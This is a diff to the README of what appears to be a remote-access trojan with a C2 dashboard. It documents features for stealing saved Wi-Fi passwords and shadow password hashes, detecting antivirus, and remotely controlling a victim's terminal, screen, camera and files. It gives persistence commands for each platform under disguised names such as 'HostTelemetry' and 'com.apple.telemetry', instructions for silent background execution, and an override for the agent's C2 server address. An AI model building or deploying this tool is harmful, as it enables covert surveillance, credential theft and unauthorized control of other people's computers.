@@ -12,8 +12,7 @@
 
 <p align="left">
   <img src="https://readme-typing-svg.demolab.com?font=Orbitron&weight=700&size=30&pause=19900&color=00F2FF&center=false&vCenter=true&width=800&height=70&lines=Render+C2+Server+Setup" 
-alt="Typing Banner"
- />
+alt="Typing Banner"/>
 </p>
 
 > **⚠️ Prerequisite**:
@@ -35,8 +34,7 @@ alt="Typing Banner"
 
 <p align="left">
   <img src="https://readme-typing-svg.demolab.com?font=Orbitron&weight=700&size=30&pause=19900&color=00F2FF&center=false&vCenter=true&width=800&height=70&lines=Build+and+Compilation+Guide" 
-alt="Typing Banner"
- />
+alt="Typing Banner"/>
 </p>
 
 ### Interactive Build Wizard (`build.sh`)
@@ -61,8 +59,7 @@ You can also pass command line arguments directly for non-interactive builds:
 
 <p align="left">
   <img src="https://readme-typing-svg.demolab.com?font=Orbitron&weight=700&size=30&pause=19900&color=00F2FF&center=false&vCenter=true&width=800&height=70&lines=OS-Specific+Header+Branding" 
-alt="Typing Banner"
- />
+alt="Typing Banner"/>
 </p>
 
 The **Desktop Agent** automatically detects the target OS (`runtime.GOOS`) and dynamically serves embedded OS-branded header images on the web dashboard:
@@ -78,31 +75,28 @@ The **Desktop Agent** automatically detects the target OS (`runtime.GOOS`) and d
 ---
 
 <p align="left">
-  <img src="https://readme-typing-svg.demolab.com?font=Orbitron&weight=700&size=30&pause=19900&color=00F2FF&center=false&vCenter=true&width=800&height=70&lines=Expanded+Hardware+and+Security+Telemetry" 
-alt="Typing Banner"
- />
+  <img src="https://readme-typing-svg.demolab.com?font=Orbitron&weight=700&size=30&pause=19900&color=00F2FF&center=false&vCenter=true&width=800&height=70&lines=Expanded+Hardware+and+Security+Telemetry" alt="Typing Banner"/>
 </p>
 
-The **Hardware** tab (`renderDevicePage`) features a glowing **cyan interface** with rich system intelligence:
+The **Hardware** tab (`renderDevicePage`) with **rich system intelligence**:
 
 - **System & CPU Architecture**: Processor model string (e.g. `Apple M1 Max`, `Intel Core i7`, `AMD Ryzen`), logical core count, OS kernel/build version, system uptime.
-- **Memory & Primary Disk Storage**: Total system RAM capacity, available RAM, root volume disk capacity, available free space.
+- **Memory & Primary Disk Storage**: Total system **RAM capacity, available RAM, root volume disk capacity, available free space**.
 - **Saved Wi-Fi Profiles & Plain-Text Passwords**: Automated extraction of saved Wi-Fi SSIDs and plain-text WPA2/WPA3 keys (`netsh` on Windows, Keychain query on macOS, `nmcli` on Linux).
-- **Endpoint Security & Antivirus Defenses**: Active antivirus product detection (Windows Defender, Gatekeeper & FileVault on macOS, SELinux & UFW on Linux).
-- **LAN Discovery & ARP Cache**: Local network neighbor IP and hardware MAC address enumeration (`arp -a`).
-- **Network Interfaces**: Physical MAC addresses and active adapter interface names.
+- **Endpoint Security & Antivirus Defenses**: Active antivirus **product detection** (Windows Defender, Gatekeeper & FileVault on macOS, SELinux & UFW on Linux).
+- **LAN Discovery & ARP Cache**: Local network **neighbor IP** and **hardware MAC address** enumeration (`arp -a`).
+- **Network Interfaces**: Physical **MAC addresses** and **active adapter** interface names.
 
 ---
 
 <p align="left">
   <img src="https://readme-typing-svg.demolab.com?font=Orbitron&weight=700&size=30&pause=19900&color=00F2FF&center=false&vCenter=true&width=800&height=70&lines=Root+/+Administrator+Elevation" 
-alt="Typing Banner"
- />
+alt="Typing Banner"/>
 </p>
 
-Both the **Hardware** and **Terminal** tabs feature a unified **`⚡ ELEVATE ROOT (SUDO)`** button:
-1. Clicking **`⚡ ELEVATE ROOT (SUDO)`** opens a password prompt modal.
-2. Entering the target device root/sudo credentials registers root privileges (`set-sudo <password>`).
+Both the **Hardware** and **Terminal** tabs feature a unified **`ELEVATE ROOT (SUDO)`** button:
+1. Clicking **`⚡ ELEVATE ROOT (SUDO)`** opens a password prompt.
+2. Entering the target device **root/sudo credentials** registers root privileges (`set-sudo <password>`).
 3. Unlocks **Elevated System Intelligence & Privileged Accounts**:
    - **System User Accounts & Shadow Hashes** (`/etc/shadow` on Linux, `wmic useraccount` on Windows, `dscl` human vs daemon account filter on macOS).
    - **Windows Defender Exclusion Paths** & SIP status.
@@ -112,9 +106,7 @@ Both the **Hardware** and **Terminal** tabs feature a unified **`⚡ ELEVATE ROO
 ---
 
 <p align="left">
-  <img src="https://readme-typing-svg.demolab.com?font=Orbitron&weight=700&size=30&pause=19900&color=00F2FF&center=false&vCenter=true&width=800&height=70&lines=Deployment+(No+Git+or+Go+Required+on+Target)" 
-alt="Typing Banner"
- />
+  <img src="https://readme-typing-svg.demolab.com?font=Orbitron&weight=700&size=30&pause=19900&color=00F2FF&center=false&vCenter=true&width=800&height=70&lines=Deployment+(No+Git+or+Go+Required+on+Target)" alt="Typing Banner"/>
 </p>
 
 You do **NOT** need to `git clone` or **install Go** on the **target computer**!
@@ -137,9 +129,7 @@ You do **NOT** need to `git clone` or **install Go** on the **target computer**!
 ---
 
 <p align="left">
-  <img src="https://readme-typing-svg.demolab.com?font=Orbitron&weight=700&size=30&pause=19900&color=00F2FF&center=false&vCenter=true&width=800&height=70&lines=How+Stealth+and+Background+Execution+Works" 
-alt="Typing Banner"
- />
+  <img src="https://readme-typing-svg.demolab.com?font=Orbitron&weight=700&size=30&pause=19900&color=00F2FF&center=false&vCenter=true&width=800&height=70&lines=How+Stealth+and+Background+Execution+Works" alt="Typing Banner"/>
 </p>
 
 ### On Windows (Zero Window Pop-Up)
@@ -152,6 +142,8 @@ To make it **automatically start** every time **Windows reboots** (AutoRun Persi
 reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "HostTelemetry" /t REG_SZ /d "C:\Path\To\SystemSecurityService.exe" /f
 ```
 
+---
+
 ### On macOS & Linux (Silent Background Execution)
 On **Mac** & **Linux**, launch the binary detached from the **terminal** so closing the **terminal** window does **not** stop the agent:
 
@@ -159,7 +151,7 @@ On **Mac** & **Linux**, launch the binary detached from the **terminal** so clos
 nohup ./SystemSecurityService >/dev/null 2>&1 &
 ```
 
-#### macOS Reboot Persistence (`launchd`)
+### macOS Reboot Persistence (`launchd`)
 Create a **LaunchAgent** in `~/Library/LaunchAgents/com.apple.telemetry.plist`:
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -180,7 +172,9 @@ Create a **LaunchAgent** in `~/Library/LaunchAgents/com.apple.telemetry.plist`:
 </plist>
 ```
 
-#### Linux Reboot Persistence (`systemd`)
+---
+
+### Linux Reboot Persistence (`systemd`)
 Create a user **systemd service** in `~/.config/systemd/user/labrats-agent.service`:
 ```ini
 [Unit]
@@ -205,8 +199,7 @@ systemctl --user start labrats-agent.service
 
 <p align="left">
   <img src="https://readme-typing-svg.demolab.com?font=Orbitron&weight=700&size=30&pause=19900&color=00F2FF&center=false&vCenter=true&width=800&height=70&lines=Runtime+Environment+Override" 
-alt="Typing Banner"
- />
+alt="Typing Banner"/>
 </p>
 
 You can **override the target C2 server URL** dynamically when launching the agent without re-compiling:
@@ -219,11 +212,10 @@ C2_URL="https://your-custom-c2.onrender.com" ./SystemSecurityService
 
 <p align="left">
   <img src="https://readme-typing-svg.demolab.com?font=Orbitron&weight=700&size=30&pause=19900&color=00F2FF&center=false&vCenter=true&width=800&height=70&lines=Connecting+From+Your+C2+Dashboard" 
-alt="Typing Banner"
- />
+alt="Typing Banner"/>
 </p>
 
-#### As soon as the binary launches on the target computer:
+### As soon as the binary launches on the target computer:
 1. It **connects** back to your **C2 server** (`https://your-c2-server.onrender.com`).
 2. It appears on your `CONNECTED_TARGETS` list with device ID `WINDOWS-...`, `DARWIN-...`, or `LINUX-...`.
 3. Click **CONNECT** from any **web browser** or phone to **remotely control** its **Terminal**, **Ghost Screen**, **Optics**, and **File System**.
